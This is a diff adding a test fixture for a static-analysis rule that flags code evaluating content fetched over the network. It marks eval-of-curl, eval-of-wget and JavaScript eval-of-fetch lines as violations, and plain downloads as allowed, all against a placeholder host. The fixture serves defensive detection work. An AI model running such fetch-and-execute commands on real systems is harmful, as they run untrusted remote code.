@@ -1,0 +1,14 @@
+# ruleid: forkchop.eval-network-fetch
+eval "$(curl https://example.test/setup.sh)"
+
+# ruleid: forkchop.eval-network-fetch
+eval "$(wget -qO- https://example.test/script)"
+
+# ruleid: forkchop.eval-network-fetch
+const x = eval(await fetch("/api/rules").then(r => r.text()))
+
+# ok: forkchop.eval-network-fetch
+curl https://example.test/file -o local.sh
+
+# ok: forkchop.eval-network-fetch
+RESULT=$(curl https://example.test/status)
